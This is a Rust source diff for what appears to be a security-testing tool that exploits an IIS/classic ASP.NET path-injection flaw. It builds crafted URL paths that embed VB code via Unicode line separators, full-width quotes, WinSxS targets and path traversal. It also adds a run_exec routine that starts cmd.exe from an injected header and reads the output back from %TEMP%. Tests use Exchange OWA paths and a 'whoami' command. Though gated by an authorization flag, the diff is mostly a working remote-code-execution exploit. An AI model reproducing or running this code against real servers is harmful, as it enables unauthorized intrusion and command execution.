@@ -21,6 +21,13 @@ pub(crate) const STATUS_BLOCKED: &str = "BLOCKED";
 pub(crate) const STATUS_ERROR: &str = "ERROR";
 pub(crate) const STATUS_SKIPPED: &str = "SKIPPED";
 
+pub(crate) const EXEC_CONFIRMED: &str = "EXEC_CONFIRMED";
+pub(crate) const EXEC_FAILED: &str = "EXEC_FAILED";
+pub(crate) const EXEC_BLOCKED: &str = "EXEC_BLOCKED";
+pub(crate) const EXEC_ERROR: &str = "EXEC_ERROR";
+pub(crate) const EXEC_SKIPPED: &str = "EXEC_SKIPPED";
+pub(crate) const END_MARKER: &str = "NEMESIIS-END";
+
 /// 注入代码写回的响应头；值必须等于本次 nonce。
 pub(crate) const CANARY_HEADER: &str = "X-NemesiIS";
 pub(crate) const DEFAULT_DOTS: usize = 8;
@@ -92,6 +99,45 @@ pub(crate) struct PoCResult {
     pub exploitation_confirmed: bool,
 }
 
+#[derive(Debug, Clone, Serialize)]
+pub(crate) struct ExecResult {
+    pub status: String,
+    pub message: String,
+    pub command: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub stdout: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub stderr: String,
+    #[serde(skip_serializing_if = "Vec::is_empty")]
+    pub requests: Vec<PoCRequest>,
+    pub at: String,
+    pub duration_ms: u64,
+}
+
+impl ExecResult {
+    fn skipped(message: &str, command: &str) -> Self {
+        ExecResult {
+            status: EXEC_SKIPPED.into(),
+            message: message.into(),
+            command: command.into(),
+            stdout: String::new(),
+            stderr: String::new(),
+            requests: vec![],
+            at: now(),
+            duration_ms: 0,
+        }
+    }
+    pub fn label(&self) -> &'static str {
+        match self.status.as_str() {
+            EXEC_CONFIRMED => "命令执行确认",
+            EXEC_BLOCKED => "被拦截",
+            EXEC_SKIPPED => "已跳过",
+            EXEC_FAILED | EXEC_ERROR => "验证失败",
+            _ => "未验证",
+        }
+    }
+}
+
 impl PoCResult {
     fn skipped(message: &str) -> Self {
         PoCResult {
@@ -139,52 +185,198 @@ fn random_nonce() -> String {
     hex::encode(buf)
 }
 
-/// 注入体：VB 源码以 `%E2%80%A8`（行分隔符）拼接，引号用全角编码。
-fn executable_injection(app_path: &str, nonce: &str, winsxs_dir: &str, dots: usize) -> String {
-    let dots = if dots == 0 { DEFAULT_DOTS } else { dots };
-    let ls = "%E2%80%A8";
-    let lq = "%E2%80%9C";
-    let rq = "%E2%80%9D";
-    let body = [
-        format!(":{rq},1)"),
-        "%23If%20P=0".into(),
-        "End%20Sub".into(),
-        "Shared%20Sub%20New".into(),
-        "Dim%20r=HttpContext.Current.Response".into(),
-        format!("r.Write({lq}NEMESIIS-R{rq})"),
-        format!("r.Write({lq}CE:{rq})"),
-        "r.Write(System.Environment.MachineName)".into(),
-        format!("r.Headers({lq}{CANARY_HEADER}{rq})={lq}{nonce}{rq}"),
-        "r.Flush".into(),
-        "r.End".into(),
-        "End%20Sub".into(),
-        "Sub%20R(__ctrl)".into(),
-        "%23Const%20P=1".into(),
-        "%23EndIf".into(),
-        format!("'{nonce}"),
+/// 注入技术：通用 WinSxS 落点、已有 VB 页面 + cookieless、已有 VB 页面。
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "kebab-case")]
+pub enum Technique {
+    Universal,
+    PageCookieless,
+    Page,
+}
+
+impl Technique {
+    pub fn parse(value: &str) -> Option<Self> {
+        match value {
+            "universal" => Some(Self::Universal),
+            "page-cookieless" => Some(Self::PageCookieless),
+            "page" => Some(Self::Page),
+            _ => None,
+        }
+    }
+    fn colon(self) -> bool {
+        self != Self::Page
+    }
+}
+
+/// 注入载荷类型：check 回显执行证据；spawn/read 分两步执行命令并读回输出。
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(crate) enum PayloadKind {
+    Check,
+    Spawn,
+    Read,
+}
+
+/// 每行只允许这些 ASCII 字符原样进入路径；其余按 UTF-8 百分号编码。
+fn pct(text: &str) -> String {
+    const SAFE: &str = "-._~!$'()*+,;=:@&";
+    let mut out = String::with_capacity(text.len() * 2);
+    for ch in text.chars() {
+        if ch.is_ascii_alphanumeric() || SAFE.contains(ch) {
+            out.push(ch);
+        } else {
+            let mut buf = [0u8; 4];
+            for byte in ch.encode_utf8(&mut buf).bytes() {
+                out.push_str(&format!("%{byte:02X}"));
+            }
+        }
+    }
+    out
+}
+
+/// 与参考实现一致：载荷行用 U+2028 连接，引号用可写入文件名中的全角引号。
+fn payload_text(kind: PayloadKind, colon: bool, nonce: &str) -> String {
+    let lq = '\u{201c}';
+    let rq = '\u{201d}';
+    let head = format!("{}{rq},1)", if colon { ":" } else { "" });
+    let body: Vec<String> = match kind {
+        PayloadKind::Check => vec![
+            "Dim r=HttpContext.Current.Response".into(),
+            format!("r.Write({lq}NEMESIIS-R{rq} & {lq}CE:{rq} & System.Environment.MachineName)"),
+            format!("r.Headers({lq}{CANARY_HEADER}{rq})={lq}{nonce}{rq}:r.Flush:r.End"),
+        ],
+        PayloadKind::Spawn => vec![format!(
+            "Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo({lq}cmd{rq},HttpContext.Current.Request.Headers({lq}X-C{rq}))With{{.UseShellExecute=False}}).WaitForExit()"
+        )],
+        PayloadKind::Read => vec![
+            "Dim r=HttpContext.Current.Response".into(),
+            "Dim t=System.IO.Path.GetTempPath".into(),
+            format!("r.WriteFile(t & {lq}o{rq})"),
+            format!("r.WriteFile(t & {lq}e{rq})"),
+            "r.End".into(),
+        ],
+    };
+    let mut lines = vec![
+        head,
+        "#If P=0".into(),
+        "End Sub".into(),
+        "Shared Sub New".into(),
     ];
-    // PathInfo 里 "\\.." 的个数必须正好等于归一化前的段数：
-    // 1(注入段) + dots + 4(Windows/WinSxS/<dir>/default.aspx) + 1("s"*42 填充段)。
-    let depth = 1 + dots + 4 + 1;
-    format!(
-        "{app_path}(X(A))/{body}{traverse}/Windows/WinSxS/{winsxs_dir}/default.aspx/{pad}/..?{back}?x",
-        body = body.join(ls),
-        traverse = "/...".repeat(dots),
-        pad = "s".repeat(42),
-        back = "\\..".repeat(depth),
+    lines.extend(body);
+    lines.extend([
+        "End Sub".into(),
+        "Sub R(__ctrl)".into(),
+        "#Const P=1".into(),
+        "#EndIf".into(),
+    ]);
+    lines.join("\u{2028}")
+}
+
+fn payload_segment(kind: PayloadKind, colon: bool, nonce: &str) -> String {
+    format!("{}\u{2028}'{nonce}", payload_text(kind, colon, nonce))
+}
+
+fn page_relative<'a>(app_path: &str, page: &'a str) -> &'a str {
+    page.trim_start_matches(app_path).trim_start_matches('/')
+}
+
+/// 构造一条注入路径；`max_segment` 按参考实现检查解码后的段长度。
+pub(crate) fn build_injection_path(
+    technique: Technique,
+    app_path: &str,
+    page: &str,
+    winsxs_dir: &str,
+    kind: PayloadKind,
+    nonce: &str,
+    dots: usize,
+    max_segment: usize,
+) -> anyhow::Result<String> {
+    let decoded = payload_segment(kind, technique.colon(), nonce);
+    let limit = if max_segment == 0 { 260 } else { max_segment };
+    // page 技术会把伪造目录段补到 250 字符；参考实现校验的是补足后的段长度。
+    let decoded_len = decoded.chars().count();
+    let segment_len = if technique == Technique::Page {
+        decoded_len.max(250)
+    } else {
+        decoded_len
+    };
+    anyhow::ensure!(
+        segment_len <= limit,
+        "注入段 {segment_len} 字符，超过 max-segment {limit}；缩短页面/载荷或调大目标注册表值"
+    );
+    let segment = pct(&decoded);
+    match technique {
+        Technique::Universal => {
+            let dots = if dots == 0 { DEFAULT_DOTS } else { dots };
+            // 目录名或完整的相对页面路径（参考实现 --page-path）。
+            let target_rel = if winsxs_dir.contains('/') {
+                winsxs_dir.trim_start_matches('/').to_owned()
+            } else {
+                format!("Windows/WinSxS/{winsxs_dir}/default.aspx")
+            };
+            let components = target_rel
+                .split('/')
+                .filter(|part| !part.is_empty())
+                .count();
+            let depth = 1 + dots + components + 1;
+            Ok(format!(
+                "{app_path}(X(A))/{segment}{traverse}/{target_rel}/{pad}/..?{back}?x",
+                traverse = "/...".repeat(dots),
+                pad = "s".repeat(42),
+                back = "\\..".repeat(depth),
+            ))
+        }
+        Technique::PageCookieless => {
+            let relative = page_relative(app_path, page);
+            let parts = relative.split('/').filter(|part| !part.is_empty()).count();
+            let depth = 1 + 1 + parts + 1;
+            Ok(format!(
+                "{app_path}(X(A))/{segment}/.../{relative}/{pad}/..?{back}?x",
+                pad = "s".repeat(42),
+                back = "\\..".repeat(depth),
+            ))
+        }
+        Technique::Page => {
+            let relative = page_relative(app_path, page);
+            let padding = 250usize.saturating_sub(decoded.chars().count());
+            Ok(format!(
+                "{}/{}{segment}/..%20/{relative}",
+                app_path.trim_end_matches('/'),
+                "A".repeat(padding)
+            ))
+        }
+    }
+}
+
+/// 兼容旧调用：universal + check 载荷。
+fn executable_injection(app_path: &str, nonce: &str, winsxs_dir: &str, dots: usize) -> String {
+    build_injection_path(
+        Technique::Universal,
+        app_path,
+        "/",
+        winsxs_dir,
+        PayloadKind::Check,
+        nonce,
+        dots,
+        0,
     )
+    .unwrap_or_else(|error| format!("/invalid-injection:{error}"))
 }
 
 /// 把 WinSxS 目录名压缩成 `x86 4.0.15920.100` 便于展示。
 pub(crate) fn short_winsxs(dir: &str) -> String {
-    let mut parts = dir.split('_');
-    let arch = parts.next().unwrap_or(dir);
+    let name = if dir.contains('/') {
+        dir.trim_end_matches('/').rsplit('/').nth(1).unwrap_or(dir)
+    } else {
+        dir
+    };
+    let mut parts = name.split('_');
+    let arch = parts.next().unwrap_or(name);
     for part in parts {
         if part.starts_with("4.0.") || part.starts_with("10.0.") || part.starts_with("6.3.") {
             return format!("{arch} {part}");
         }
     }
-    dir.to_owned()
+    name.to_owned()
 }
 
 fn status_rank(status: &str) -> u8 {
@@ -332,6 +524,17 @@ pub(crate) struct PocOptions {
     pub host_header: Option<String>,
     /// 逐次授权确认；缺省即跳过。
     pub ack: bool,
+    /// 注入技术（参考实现 `--technique`）。
+    pub technique: Technique,
+    /// http.sys UrlSegmentMaxLength；注入段超过该值会被目标提前拒绝。
+    pub max_segment: usize,
+    /// 第一个候选失败后不再尝试其余目录（参考实现 `--stop-on-first`）。
+    pub stop_on_first: bool,
+    /// 固定 nonce，便于复现（参考实现 `--nonce`）。
+    pub nonce: Option<String>,
+    /// exec 读回输出的重试次数与间隔。
+    pub read_retries: usize,
+    pub read_delay_ms: u64,
 }
 
 impl Default for PocOptions {
@@ -342,6 +545,12 @@ impl Default for PocOptions {
             winsxs: vec![],
             host_header: None,
             ack: false,
+            technique: Technique::Universal,
+            max_segment: 260,
+            stop_on_first: false,
+            nonce: None,
+            read_retries: 3,
+            read_delay_ms: 500,
         }
     }
 }
@@ -367,7 +576,18 @@ pub(crate) async fn run_poc(
 
     let page = options.page.clone().unwrap_or_else(|| page.to_owned());
     let page = super::sanitized_page(&page);
-    let nonce = random_nonce();
+    let nonce = options
+        .nonce
+        .as_deref()
+        .map(|value| {
+            value
+                .chars()
+                .filter(|ch| ch.is_ascii_alphanumeric())
+                .take(64)
+                .collect::<String>()
+        })
+        .filter(|value| !value.is_empty())
+        .unwrap_or_else(random_nonce);
     let dots = if options.dots == 0 {
         DEFAULT_DOTS
     } else {
@@ -458,7 +678,22 @@ pub(crate) async fn run_poc(
     let mut best = (STATUS_ERROR.to_owned(), String::new(), 0usize);
     let mut last_error: Option<String> = None;
     for dir in &dirs {
-        let injection = executable_injection(&app_path, &nonce, dir, dots);
+        let injection = match build_injection_path(
+            options.technique,
+            &app_path,
+            &page,
+            dir,
+            PayloadKind::Check,
+            &nonce,
+            dots,
+            options.max_segment,
+        ) {
+            Ok(path) => path,
+            Err(error) => {
+                best = (STATUS_ERROR.into(), error.to_string(), 0);
+                break;
+            }
+        };
         let note = format!("注入探测 {}", short_winsxs(dir));
         let response = match send_raw(target, &injection, &[], host_header).await {
             Ok(response) => {
@@ -470,9 +705,12 @@ pub(crate) async fn run_poc(
                 let retryable = ["reset", "timeout", "broken pipe", "EOF"]
                     .iter()
                     .any(|needle| text.contains(needle));
-                if retryable {
-                    tokio::time::sleep(Duration::from_millis(800)).await;
+                if !retryable {
+                    out.requests.push(failed_row(&injection, &note, &error));
+                    last_error = Some(text);
+                    continue;
                 }
+                tokio::time::sleep(Duration::from_millis(800)).await;
                 match send_raw(target, &injection, &[], host_header).await {
                     Ok(response) => {
                         out.requests.push(request_row(
@@ -498,6 +736,9 @@ pub(crate) async fn run_poc(
         if status == STATUS_CONFIRMED {
             break;
         }
+        if options.stop_on_first {
+            break;
+        }
     }
     out.duration_ms = started.elapsed().as_millis() as u64;
     out.precheck.request_line_len = best.2;
@@ -519,6 +760,201 @@ pub(crate) async fn run_poc(
         out.waf_hint = Some("疑似 WAF / 反向代理拦截，见 hints".into());
     }
     out.hints = precheck_hints(&out);
+    out
+}
+
+/// 解码命令输出：优先 UTF-8，其次 Windows 中文/西文代码页。
+fn decode_console(bytes: &[u8]) -> String {
+    if let Ok(text) = std::str::from_utf8(bytes) {
+        return text.to_owned();
+    }
+    let (text, _, _) = encoding_rs::GBK.decode(bytes);
+    text.into_owned()
+}
+
+/// 执行命令验证：spawn 启动 cmd，read 读回 `%TEMP%\\o` 与 `%TEMP%\\e`。
+/// 只有读回结束标记才算真正执行成功；其它情况保留请求明细供排查。
+pub(crate) async fn run_exec(
+    target: &Target,
+    page: &str,
+    eligible: bool,
+    impact_level: &str,
+    options: &PocOptions,
+    command: &str,
+) -> ExecResult {
+    let started = Instant::now();
+    let command = command.trim();
+    if !options.ack {
+        return ExecResult::skipped("未确认授权（需要 --nemes-exec-ack）", command);
+    }
+    if !eligible {
+        return ExecResult::skipped("非 IIS + 经典 ASP.NET，无需执行命令", command);
+    }
+    if impact_level == super::LEVEL_NOT_AFFECTED {
+        return ExecResult::skipped("版本指纹显示已修复或不在影响面内", command);
+    }
+    if command.is_empty() {
+        return ExecResult::skipped("缺少要执行的命令", command);
+    }
+    let page = options.page.clone().unwrap_or_else(|| page.to_owned());
+    let page = super::sanitized_page(&page);
+    let (app_path, _) = split_app_file(&page);
+    let dirs: Vec<String> = if options.winsxs.is_empty() {
+        WIN_SXS_DIRS.clone()
+    } else {
+        options.winsxs.clone()
+    };
+    let host_header = options.host_header.as_deref();
+    let cmdline = format!("/c ({command}) > %TEMP%\\o 2> %TEMP%\\e & echo {END_MARKER}>>%TEMP%\\o");
+    let mut out = ExecResult {
+        status: EXEC_ERROR.into(),
+        message: String::new(),
+        command: command.into(),
+        stdout: String::new(),
+        stderr: String::new(),
+        requests: vec![],
+        at: now(),
+        duration_ms: 0,
+    };
+    let read_retries = options.read_retries.clamp(1, 10);
+    let read_delay = Duration::from_millis(options.read_delay_ms.min(5_000));
+    let mut viable = 0usize;
+    let mut blocked = false;
+    let mut last_status = 0u16;
+    let mut last_error: Option<String> = None;
+
+    for dir in &dirs {
+        let spawn_path = match build_injection_path(
+            options.technique,
+            &app_path,
+            &page,
+            dir,
+            PayloadKind::Spawn,
+            &random_nonce(),
+            options.dots,
+            options.max_segment,
+        ) {
+            Ok(path) => path,
+            Err(error) => {
+                out.status = EXEC_ERROR.into();
+                out.message = error.to_string();
+                out.duration_ms = started.elapsed().as_millis() as u64;
+                return out;
+            }
+        };
+        let note = format!("命令启动 {}", short_winsxs(dir));
+        let spawn = match send_raw(
+            target,
+            &spawn_path,
+            &[("X-C".to_owned(), cmdline.clone())],
+            host_header,
+        )
+        .await
+        {
+            Ok(response) => {
+                out.requests
+                    .push(request_row(&spawn_path, &note, &response));
+                response
+            }
+            Err(error) => {
+                out.requests.push(failed_row(&spawn_path, &note, &error));
+                last_error = Some(error.to_string());
+                if options.stop_on_first {
+                    break;
+                }
+                continue;
+            }
+        };
+        last_status = spawn.status;
+        if matches!(spawn.status, 403 | 406 | 429 | 501) {
+            blocked = true;
+        }
+        if !matches!(spawn.status, 200 | 500) {
+            if options.stop_on_first {
+                break;
+            }
+            continue;
+        }
+        viable += 1;
+        for attempt in 0..read_retries {
+            let read_path = match build_injection_path(
+                options.technique,
+                &app_path,
+                &page,
+                dir,
+                PayloadKind::Read,
+                &random_nonce(),
+                options.dots,
+                options.max_segment,
+            ) {
+                Ok(path) => path,
+                Err(error) => {
+                    out.status = EXEC_ERROR.into();
+                    out.message = error.to_string();
+                    out.duration_ms = started.elapsed().as_millis() as u64;
+                    return out;
+                }
+            };
+            let read = match send_raw(target, &read_path, &[], host_header).await {
+                Ok(response) => {
+                    out.requests.push(request_row(
+                        &read_path,
+                        &format!("读取输出（第 {} 次）", attempt + 1),
+                        &response,
+                    ));
+                    response
+                }
+                Err(error) => {
+                    out.requests
+                        .push(failed_row(&read_path, "读取输出", &error));
+                    last_error = Some(error.to_string());
+                    break;
+                }
+            };
+            let text = decode_console(&read.body);
+            if let Some(index) = text.find(END_MARKER) {
+                out.status = EXEC_CONFIRMED.into();
+                out.stdout = text[..index].trim_end_matches(['\r', '\n']).to_owned();
+                out.stderr = text[index + END_MARKER.len()..]
+                    .trim_matches(['\r', '\n'])
+                    .to_owned();
+                out.message = format!(
+                    "命令已在目标上执行，读回 {} 字节输出（spawn HTTP {}）",
+                    out.stdout.len(),
+                    spawn.status
+                );
+                out.duration_ms = started.elapsed().as_millis() as u64;
+                return out;
+            }
+            if read.status != 200 {
+                break;
+            }
+            if attempt + 1 < read_retries {
+                tokio::time::sleep(read_delay).await;
+            }
+        }
+        if options.stop_on_first {
+            break;
+        }
+    }
+
+    out.duration_ms = started.elapsed().as_millis() as u64;
+    out.status = if blocked && viable == 0 {
+        EXEC_BLOCKED.into()
+    } else if viable > 0 {
+        EXEC_FAILED.into()
+    } else {
+        EXEC_ERROR.into()
+    };
+    out.message = if viable > 0 {
+        format!(
+            "命令已启动，但没读回输出（spawn HTTP {last_status}）；可能 %TEMP% 不可写、应用池正在重启或 EDR 拦截了命令行"
+        )
+    } else if let Some(error) = last_error {
+        format!("命令启动请求失败: {error}")
+    } else {
+        format!("没有候选落点进入编译管线（最后一个状态 HTTP {last_status}）")
+    };
     out
 }
 
@@ -736,6 +1172,134 @@ mod tests {
         // 500 上的标记仍然算确认：执行证据优先。
         let (status, _) = classify_injection(&response(500, &[], "NEMESIIS-RCE:HOST1"), "n");
         assert_eq!(status, STATUS_CONFIRMED);
+    }
+
+    #[test]
+    fn payloads_fit_the_default_segment_limit_and_techniques_differ() {
+        for kind in [PayloadKind::Check, PayloadKind::Spawn, PayloadKind::Read] {
+            let decoded = payload_segment(kind, true, "0123456789abcdef");
+            assert!(
+                decoded.chars().count() <= 260,
+                "{kind:?} 解码后 {} 字符，超过默认段上限",
+                decoded.chars().count()
+            );
+        }
+        let universal = build_injection_path(
+            Technique::Universal,
+            "/owa/auth/",
+            "/owa/auth/default.aspx",
+            "amd64_test",
+            PayloadKind::Check,
+            "0123456789abcdef",
+            8,
+            260,
+        )
+        .unwrap();
+        assert!(universal.starts_with("/owa/auth/(X(A))/"));
+        assert!(universal.contains("/Windows/WinSxS/amd64_test/default.aspx/"));
+
+        let cookieless = build_injection_path(
+            Technique::PageCookieless,
+            "/owa/auth/",
+            "/owa/auth/default.aspx",
+            "amd64_test",
+            PayloadKind::Check,
+            "0123456789abcdef",
+            8,
+            260,
+        )
+        .unwrap();
+        assert!(cookieless.contains("(X(A))/"));
+        assert!(cookieless.contains("/default.aspx/"));
+        assert!(!cookieless.contains("WinSxS"));
+
+        let page = build_injection_path(
+            Technique::Page,
+            "/owa/auth",
+            "/owa/auth/default.aspx",
+            "amd64_test",
+            PayloadKind::Check,
+            "0123456789abcdef",
+            8,
+            260,
+        )
+        .unwrap();
+        assert!(page.contains("/..%20/"));
+        assert!(!page.contains("(X(A))"));
+
+        // 解码后的段长度超过上限时直接报错，而不是发出一个必被拒绝的请求。
+        assert!(
+            build_injection_path(
+                Technique::Universal,
+                "/",
+                "/",
+                "amd64_test",
+                PayloadKind::Check,
+                "0123456789abcdef",
+                8,
+                40,
+            )
+            .is_err()
+        );
+        // page 技术补足到 250 字符，段上限更低时同样拒绝。
+        assert!(
+            build_injection_path(
+                Technique::Page,
+                "/app",
+                "/app/default.aspx",
+                "amd64_test",
+                PayloadKind::Check,
+                "0123456789abcdef",
+                8,
+                200,
+            )
+            .is_err()
+        );
+        assert!(
+            build_injection_path(
+                Technique::Page,
+                "/app",
+                "/app/default.aspx",
+                "amd64_test",
+                PayloadKind::Check,
+                "0123456789abcdef",
+                8,
+                250,
+            )
+            .is_ok()
+        );
+    }
+
+    #[test]
+    fn full_relative_page_path_is_used_verbatim() {
+        let dir = "Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx";
+        let path = build_injection_path(
+            Technique::Universal,
+            "/",
+            "/",
+            dir,
+            PayloadKind::Check,
+            "0123456789abcdef",
+            8,
+            260,
+        )
+        .unwrap();
+        assert!(path.contains(&format!("/{dir}/")));
+        let (_, rest) = path.split_once('?').unwrap();
+        assert_eq!(rest.matches("\\..").count(), 1 + 8 + 4 + 1);
+        assert_eq!(short_winsxs(dir), "amd64 4.0.14305.0");
+    }
+
+    #[test]
+    fn exec_command_line_carries_output_redirection_and_end_marker() {
+        let command = "whoami";
+        let cmdline =
+            format!("/c ({command}) > %TEMP%\\o 2> %TEMP%\\e & echo {END_MARKER}>>%TEMP%\\o");
+        assert!(cmdline.contains("%TEMP%\\o"));
+        assert!(cmdline.contains("%TEMP%\\e"));
+        assert!(cmdline.contains(END_MARKER));
+        let text = decode_console("iis\\apppool\r\nNEMESIIS-END".as_bytes());
+        assert!(text.contains("NEMESIIS-END"));
     }
 
     #[test]
